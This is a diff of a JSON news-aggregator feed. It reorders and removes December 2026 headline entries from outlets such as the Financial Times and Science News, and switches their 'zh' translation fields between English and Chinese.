+     "link": "https://www.ft.com/content/7be3e3f9-4015-4adf-b2e2-fb513081e4b8?syn-25a6b1a6=1",
+     "pubDate": "Sun, 20 Dec 2026 05:00:02 GMT",
+     "summary": "Governments must ‘urgently’ game-plan how they would replace income from labour if more jobs are automated, experts warn",
+     "source": "Financial Times",
+     "zh": "欧洲警告人工智能革命对税收收入的威胁"
+    },
+    {
      "title": "How Iran fought back",
      "link": "https://ig.ft.com/iran-fightback?syn-25a6b1a6=1",
      "pubDate": "Sun, 20 Dec 2026 05:00:02 GMT",
@@ -2415,14 +2431,6 @@
      "summary": "Quasi-statistical attempt to rate humanity’s chances of surviving an AI apocalypse",
      "source": "Financial Times",
      "zh": "Year in a word: P(doom)"
-    },
-    {
-     "title": "Europe warned of threat to tax revenues from AI revolution",
-     "link": "https://www.ft.com/content/7be3e3f9-4015-4adf-b2e2-fb513081e4b8?syn-25a6b1a6=1",
-     "pubDate": "Sun, 20 Dec 2026 05:00:02 GMT",
-     "summary": "Governments must ‘urgently’ game-plan how they would replace income from labour if more jobs are automated, experts warn",
-     "source": "Financial Times",
-     "zh": "Europe warned of threat to tax revenues from AI revolution"
     },
     {
      "title": "iShares iBonds Oct 2028 Term TIPS ETF declares quarterly distribution of $0.4079",
@@ -2462,7 +2470,7 @@
      "pubDate": "Sat, 19 Dec 2026 23:00:00 GMT",
      "summary": "“He currently rents and has $30,000 in debt, which isn’t unusual for someone his age.”",
      "source": "MarketWatch",
-     "zh": "My son will receive a $300,000 settlement from a lawsuit. How do we protect it from the IRS?"
+     "zh": "我儿子将从诉讼中获得 30 万美元的和解金。我们如何保护它免受国税局的侵害？"
     },
     {
      "title": "China cancels Dune premieres over costume inspired by Dalai Lama",
@@ -2479,14 +2487,6 @@
      "summary": "",
      "source": "Seeking Alpha",
      "zh": "Trump's decision to start Iran war to be probed by Senate Democrats"
-    },
-    {
-     "title": "Vance booed by Republican activists as 2028 shadow campaign heats up",
-     "link": "https://www.ft.com/content/778fbc8e-fcea-45f4-999a-0cc07f0bd93e?syn-25a6b1a6=1",
-     "pubDate": "Sat, 19 Dec 2026 22:08:57 GMT",
-     "summary": "Tough reception at Turning Point conference highlights challenge for US vice-president and Marco Rubio as they ponder presidential runs",
-     "source": "Financial Times",
-     "zh": "2028年影子竞选活动升温，万斯遭到共和党活动人士的嘘声"
     }
    ]
   },
@@ -2502,7 +2502,7 @@
      "pubDate": "Sun, 20 Dec 2026 11:00:00 +0000",
      "summary": "NASA's Europa Clipper spacecraft captured striking infrared images of Earth during a gravity assist on the way to Jupiter's icy moon Europa.",
      "source": "Live Science",
-     "zh": "NASA's Europa Clipper spacecraft snaps mesmerizing infrared views of Earth"
+     "zh": "美国宇航局的欧罗巴快艇太空船拍摄了令人着迷的地球红外视图"
     },
     {
      "title": "What do animals do before going to 'war'?",
@@ -2534,7 +2534,7 @@
      "pubDate": "Sat, 19 Dec 2026 12:00:00 +0000",
      "summary": "Live Science spoke with Hannes Kettner and Will Lucas of UCSF about a new study of recreational psychedelic use.",
      "source": "Live Science",
-     "zh": "'We'll be able to expand that horizon': New study aims to analyze the ways people are using psychedelics 'in the wild'"
+     "zh": "“我们将能够扩大视野”：新研究旨在分析人们“在野外”使用迷幻药的方式"
     },
     {
      "title": "Are some trees immortal?",
@@ -2574,7 +2574,7 @@
      "pubDate": "Fri, 18 Dec 2026 17:15:03 +0000",
      "summary": "Like Rudolph’s red nose, the tails and some glands of white-tailed deer glow. But only under ultraviolet light.",
      "source": "Science News",
-     "zh": "White-tailed deer could help Rudolph pull Santa’s sleigh"
+     "zh": "白尾鹿可以帮助鲁道夫拉圣诞老人的雪橇"
     },
     {
      "title": "Anthropic wants to solve biology. It needs scientists’ help.",
@@ -2582,7 +2582,7 @@
      "pubDate": "Fri, 18 Dec 2026 17:00:22 +0000",
      "summary": "A new program offers up to $100 million to pursue biology conjectures generated by Claude.",
      "source": "Ars Technica Science",
-     "zh": "人类想要解决生物学问题。它需要科学家的帮助。"
+     "zh": "Anthropic wants to solve biology. It needs scientists’ help."
     },
     {
      "title": "Edible \"battery noodles\" used to power implants",
@@ -2590,7 +2590,7 @@
      "pubDate": "Fri, 18 Dec 2026 17:00:17 +0000",
      "summary": "A biodegradable battery noodle can link up with devices in the digestive tract.",
      "source": "Ars Technica Science",
-     "zh": "Edible \"battery noodles\" used to power implants"
+     "zh": "用于为植入物供电的可食用“电池面条”"
     },
     {
      "title": "We could really use Carl Sagan today",
@@ -2622,7 +2622,7 @@
      "pubDate": "Fri, 18 Dec 2026 08:09:37 EST",
      "summary": "Losing weight too quickly could mean sacrificing more than just unwanted fat. Researchers discovered that protein accounted for more than twice the proportion of early weight loss in men following a severely calorie-restricted diet compared with a more moderate diet. This loss could affect skeletal ",
      "source": "ScienceDaily",
-     "zh": "科学家揭示减肥过快的隐性成本"
+     "zh": "Scientists reveal the hidden cost of losing weight too quickly"
     },
     {
      "title": "Engineers create revolutionary new sound technology that could transform music",
@@ -2638,7 +2638,7 @@
      "pubDate": "Thu, 17 Dec 2026 16:55:00 -0500",
      "summary": "Findings pave way to clinical testing of a potential treatment for Phelan-McDermid syndrome, a rare condition that can cause intellectual disability and significant behavioral challenges.",
      "source": "MIT News",
-     "zh": "Gene therapy developed by MIT neuroscientists shows promise for rare neurodevelopment disorder"
+     "zh": "麻省理工学院神经科学家开发的基因疗法有望治疗罕见的神经发育障碍"
     },
     {
      "title": "To adapt an AI model to a small device, keep its training notes concise",
@@ -2646,7 +2646,7 @@
      "pubDate": "Thu, 17 Dec 2026 16:00:00 -0500",
      "summary": "AI models tend to write out all their calculations during training, but a new method helps them summarize those calculations, saving memory on hardware with limited computing power.",
      "source": "MIT News",
-     "zh": "To adapt an AI model to a small device, keep its training notes concise"
+     "zh": "为了使人工智能模型适应小型设备，请保持其训练笔记简洁"
     },
     {
      "title": "Celebrate the holidays with this nanoscale Christmas tree",
@@ -2662,7 +2662,7 @@
      "pubDate": "Thu, 17 Dec 2026 16:00:00 +0000",
      "summary": "At NeurIPS, researchers weighed what AI could do for science and what its growing capabilities might mean for the people who do it.",
      "source": "Science News",
-     "zh": "一次大型人工智能会议上，兴奋与职业焦虑交织在一起"
+     "zh": "Excitement and career anxiety were mixed at a major AI conference"
     },
     {
      "title": "For a galactic getaway, build a stellar engine",
@@ -2670,7 +2670,7 @@
      "pubDate": "Thu, 17 Dec 2026 14:00:00 +0000",
      "summary": "Stellar engines could take super-advanced aliens on cross-galaxy road trips.",
      "source": "Science News",
-     "zh": "For a galactic getaway, build a stellar engine"
+     "zh": "为了银河之旅，建造一个恒星引擎"
     },
     {
      "title": "Science Corp. is making a \"living\" brain implant",
@@ -2678,7 +2678,7 @@
      "pubDate": "Thu, 17 Dec 2026 13:00:01 +0000",
      "summary": "Company is working on device to treat Parkinson’s with living brain cells, electronic components.",
      "source": "Ars Technica Science",
-     "zh": "科学公司正在制造“活体”大脑植入物"
+     "zh": "Science Corp. is making a \"living\" brain implant"
     },
     {
      "title": "Scientists discover a strange Arctic microbe that eats like an animal and captures carbon like a plant",
@@ -2694,7 +2694,7 @@
      "pubDate": "Thu, 17 Dec 2026 06:43:09 EST",
      "summary": "Ancient marine worms with remarkably well-preserved genomes are helping scientists uncover the secrets of animal evolution stretching back 540 million years. A surprising discovery hidden in their DNA challenges long-held beliefs about how genetic changes drive evolutionary innovation.",
      "source": "ScienceDaily",
-     "zh": "古代“阴茎蠕虫”掌握着动物生命诞生之初的遗传秘密"
+     "zh": "Ancient “penis worms” hold genetic secrets from the dawn of animal life"
     },
     {
      "title": "Astronomers accidentally discover the most chemically pristine galaxy ever seen",
@@ -2718,7 +2718,7 @@
      "pubDate": "Wed, 16 Dec 2026 16:00:00 +0000",
      "summary": "A material made of lanthanum, scandium and hydrogen is superconducting at record-high temperatures, three teams report.",
      "source": "Science News",
-     "zh": "A new superconductor works near zero degrees Celsius"
+     "zh": "一种新的超导体在接近零摄氏度的温度下工作"
     },
     {
      "title": "These Asteroids Are Spinning So Fast, They Should Self-Destruct. Why Don’t They?",
@@ -2726,7 +2726,7 @@
      "pubDate": "Wed, 16 Dec 2026 14:55:43 +0000",
      "summary": "Newly discovered ‘superfast rotators’ are challenging what scientists assumed about the makeup of asteroids. The post These Asteroids Are Spinning So Fast, They Should Self-Destruct. Why Don’t They? first appeared on Quanta Magazine",
      "source": "Quanta Magazine",
-     "zh": "这些小行星旋转得如此之快，它们应该会自毁。他们为什么不呢？"
+     "zh": "These Asteroids Are Spinning So Fast, They Should Self-Destruct. Why Don’t They?"
     },
     {
      "title": "A Protein-Folding Expert Would Like a Word With Mathematicians",
